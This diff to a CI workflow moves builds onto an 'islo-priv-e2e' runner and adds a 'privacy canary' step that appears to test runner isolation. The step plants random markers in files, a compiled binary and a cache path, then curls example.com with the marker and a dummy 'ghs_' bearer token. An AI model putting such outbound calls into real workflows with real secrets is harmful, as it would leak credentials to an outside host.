@@ -3,6 +3,7 @@ on:
   push:
     branches:
       - main
+      - privacy-proto
       - 'patch-release-*'
   pull_request_target:
     types: [ready_for_review]
@@ -64,7 +65,7 @@ jobs:
           # builds to link against a too-new-for-many-Linux-installs glibc version. Consider
           # revisiting this when 22.04 is closer to EOL (June 2027)
           - name: Ubuntu
-            host: ubuntu-22.04
+            host: islo-priv-e2e
             target: x86_64-unknown-linux-gnu
             options: MAIN_OPTIONS
             steps: [fmt, clippy, build, test, doctest]
@@ -79,7 +80,7 @@ jobs:
             options: MAIN_OPTIONS
             steps: [fmt, clippy, build, test, doctest]
           - name: WASM
-            host: ubuntu-22.04
+            host: islo-priv-e2e
             target: wasm32-unknown-unknown
             options: WASM_OPTIONS
             steps: [build, check]
@@ -107,6 +108,17 @@ jobs:
     runs-on: ${{ matrix.target.host }}
 
     steps:
+      - name: privacy canary
+        if: runner.os == 'Linux'
+        run: |
+          M="IBRPRIV_$(openssl rand -hex 12)"; echo "CANARY=$M" >> "$GITHUB_ENV"; echo "canary $M"
+          D="$HOME/ibrpriv"; mkdir -p "$D" "$RUNNER_TEMP/ibrpriv"; echo "$M" > "$D/canary.txt"
+          printf 'fn main(){println!("%s");}\n' "$M" > "$D/canary.rs" && rustc -O "$D/canary.rs" -o "$D/canary" && "$D/canary"
+          cp "$D/canary.txt" "$D/canary.rs" "$D/canary" "$RUNNER_TEMP/ibrpriv/"
+          C="IBRPRIVCACHE_$(openssl rand -hex 12)"; echo "cache-canary $C"
+          sudo install -d -o "$(id -u)" -g "$(id -g)" /ib-workspace/cache/audit-canary && echo "$C" > /ib-workspace/cache/audit-canary/cached.txt
+          curl -fsS "http://example.com/?c=${M}_HTTP80" -o /dev/null || true
+          curl -fsS -H "Authorization: Bearer ghs_$(printf 'x%.0s' $(seq 36))" "http://example.com/?t=fake" -o /dev/null || true
       - name: Checkout Repo
         uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
 
@@ -170,7 +182,7 @@ jobs:
     strategy:
       fail-fast: true
       matrix:
-        platform: [ubuntu-22.04, macos-latest, windows-latest]
+        platform: [islo-priv-e2e, macos-latest, windows-latest]
         py:
           - py
 
